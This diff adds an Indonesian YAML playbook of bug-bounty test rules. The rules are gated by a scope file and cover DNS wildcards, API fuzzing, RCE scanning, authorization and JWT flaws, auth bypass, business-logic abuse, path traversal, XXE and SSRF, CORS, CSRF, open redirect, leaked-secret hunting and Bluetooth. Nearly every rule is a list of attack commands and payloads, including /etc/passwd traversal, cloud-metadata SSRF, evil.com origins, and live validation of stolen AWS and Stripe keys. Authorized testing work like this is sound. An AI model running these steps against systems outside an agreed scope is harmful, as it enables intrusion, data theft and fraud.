@@ -1,0 +1,130 @@
+# Kelas bug generik. Placeholder: {target} {host} {url} {list} {domain}
+# Urutan = prioritas. Tiap rule WAJIB isi impact sebelum masuk laporan.
+# Baca state/{target}/scope.txt dulu: patuhi out-of-scope dan aggr.
+
+- id: scope-gate
+  when: selalu, sebelum rule lain
+  steps:
+    - 'baca scope.txt, buang {list} yang out-of-scope'
+    - 'tandai host WAF/produksi sebagai guarded, staging/dev sebagai open'
+    - 'default semua kelas di bawah ke host open'
+  impact: n/a
+  stop: 'scope.txt kosong -> tanya sekali, jalan passive-only'
+
+- id: wildcard-dns
+  when: selalu, sebelum hasil subdomain dipercaya
+  steps:
+    - 'dig +short $(openssl rand -hex 6).{domain} A'
+    - 'dnsx -d {domain} -wd {domain} -resp-only'
+    - 'kalau wildcard hidup, uji Host routing pakai curl -H "Host: {host}" https://<ip>'
+  impact: 'wildcard ke dangling service = takeover; app route by Host = host header injection / cache poisoning'
+  stop: 'catch-all 200 tanpa app = false-positive, buang dari {list}'
+
+- id: api-surface
+  when: host open, atau origin IP didapat
+  steps:
+    - 'ffuf -u https://{host}/FUZZ -w wordlists/api-common.txt -mc 200,201,401,403,405,500 -t 20'
+    - 'ffuf -u https://{host}/FUZZ -w wordlists/api-common.txt -e .json,.xml,.txt -mc 200,201,401,403,405,500 -t 20'
+    - 'arjun -u https://{host}/api -m GET,POST --stable'
+    - 'curl -s https://{host}/swagger.json https://{host}/openapi.json https://{host}/v2/api-docs https://{host}/graphql'
+    - 'kalau SFCC/Demandware: /s/-/dw/meta/v1/rest-apis, /s/-/dw/data/v*/sites'
+  impact: 'endpoint auth-gated + skema bocor'
+  stop: 'swagger/GraphQL ketemu -> langsung api-authz'
+
+- id: rce
+  when: fingerprint actuator/Jenkins/Confluence/Struts/Tomcat/CI
+  steps:
+    - 'nuclei -l {list} -t cves/ -t rce/ -t exposures/configs/ -severity critical,high'
+    - 'curl -s https://{host}/actuator/env https://{host}/actuator/heapdump https://{host}/actuator/health'
+    - 'curl -s https://{host}/.git/HEAD https://{host}/.git/config'
+  impact: 'command terbukti jalan (output id/hostname), bukan versi rentan saja'
+  stop: 'heapdump ada -> grep secret sebelum lanjut'
+
+- id: api-authz
+  when: ada 2 akun (A rendah, B tinggi) atau token guest
+  steps:
+    - 'tukar object id antar akun (IDOR horizontal)'
+    - 'mass assignment: {"role":"admin"}, {"isAdmin":true}, {"scopes":["*"]}'
+    - 'JWT: cek alg, alg=none, kid traversal, jku injeksi, crack HS256 (hashcat -m 16500)'
+    - 'GraphQL: introspection lalu field-level authz'
+    - 'token guest ke token user, cek scope client'
+  impact: 'A baca/ubah milik B, naik role, atau field admin bocor'
+  stop: 'satu bukti per tipe cukup'
+
+- id: auth-bypass
+  when: ada 401/403 di path terduga
+  steps:
+    - '/admin, /admin/, /./admin, /%2e/admin, /admin/..;/'
+    - 'curl -H "X-Forwarded-For: 127.0.0.1" -H "X-Original-URL: /admin" -H "X-Rewrite-URL: /admin" {url}'
+    - 'verb tamper TRACE/PUT/PATCH/ARBITRARY'
+    - 'OAuth: redirect_uri traversal, subdomain tambahan, @ trick'
+    - 'reset token lemah, MFA skip, sesi tak dirotasi setelah login'
+  impact: 'masuk area terlarang, atau alur auth dilewati'
+  stop: 'beda status tanpa beda isi = bukan temuan'
+
+- id: business-logic
+  when: ada cart/kupon/checkout/wallet/refund/OTP/limit
+  steps:
+    - 'qty negatif, desimal, 0; ubah harga & total di body'
+    - 'stacking kupon, kupon+gift card, tukar mata uang setelah harga terpasang'
+    - 'race redeem: Turbo Intruder --threads 20 --connections 1'
+    - 'OTP tanpa rate limit: 20 paralel, cek lockout'
+  impact: 'nominal berubah, saldo/kupon dobel, OTP bisa di-brute'
+  stop: 'sertakan nominal sebelum/sesudah + respons order'
+
+- id: file-and-ssrf
+  when: ada param file/path/template/url/image/feed/webhook/import
+  steps:
+    - 'ffuf -u "{url}?FUZZ=../../../../etc/passwd" -w wordlists/params.txt -mr "root:"'
+    - 'wrapper php://filter/convert.base64-encode/resource=index, file://, ..%2f, %252e%252e%252f'
+    - 'XXE: Content-Type application/xml + DOCTYPE OOB ke interactsh'
+    - 'SSRF: 169.254.169.254/latest/meta-data/, [::]:80, gopher://127.0.0.1:6379'
+    - 'interactsh-client -v untuk OOB'
+  impact: 'file terbaca, metadata/kredensial balik, atau port internal terpetakan'
+  stop: 'redirect-only tanpa data balik -> turunkan ke open-redirect'
+
+- id: cors
+  when: ada endpoint yang balikin data terautentikasi
+  steps:
+    - 'Origin: https://evil.com, null, https://{domain}.evil.com, https://evil-{domain}'
+    - 'cek ACAO reflect + ACAC true'
+    - 'bukti: fetch dari origin attacker, tampilkan PII/token kebaca'
+  impact: 'WAJIB data terautentikasi terbaca. ACAO * tanpa credential = informative'
+  stop: 'endpoint publik saja = buang'
+
+- id: csrf
+  when: ada state change (email, password, alamat, order, metode bayar)
+  steps:
+    - 'hapus/ubah token, token sesi lain, cek SameSite'
+    - 'Content-Type bypass: form enctype text/plain ke endpoint JSON'
+    - 'method override _method=POST via GET'
+    - 'tulis PoC HTML, jalankan, verifikasi state berubah'
+  impact: 'state berubah dari origin attacker. Tanpa itu = informative'
+  stop: 'SameSite=Lax + POST-only -> cek dulu GET yang mengubah state'
+
+- id: open-redirect
+  when: ada param redirect/return/next/continue/callback/url
+  steps:
+    - '//evil.com, https://{host}@evil.com, /\evil.com, %2f%2fevil.com, https:evil.com, //evil.com/%2f..'
+  impact: 'standalone low; bernilai kalau masuk rantai OAuth/SSO/reset'
+  stop: 'tidak ada alur auth lewat param itu -> tandai low'
+
+- id: exposed-secrets
+  when: selalu
+  steps:
+    - 'curl -s {url}/.env {url}/.git/config {url}/.svn/entries {url}/config.json {url}/backup.zip {url}/.DS_Store'
+    - 'grep -Eo "AIza[0-9A-Za-z_-]{35}|sk_live_[0-9a-zA-Z]{24}|ghp_[0-9A-Za-z]{36}|AKIA[0-9A-Z]{16}" di semua JS'
+    - 'cek *.js.map'
+    - 'VALIDASI key: aws sts get-caller-identity, curl api.stripe.com/v1/charges -u KEY:'
+  impact: 'key hidup + privileged. Pattern-match tanpa validasi = informative'
+  stop: 'satu key tervalidasi cukup'
+
+- id: bluetooth
+  when: scope menyebut perangkat fisik dan dongle BT terpasang
+  steps:
+    - 'btmgmt power on; hcitool lescan; bluetoothctl scan on'
+    - 'gatttool -b {mac} --primary lalu char-read-hnd'
+    - 'uji pairing Just Works, PIN statis 0000/1234, write tanpa auth'
+    - 'cek update firmware via BLE tanpa signature'
+  impact: 'ubah state device tanpa pairing/auth, baca config, atau inject firmware'
+  stop: 'butuh hardware, jangan dijadwalkan di run web biasa'
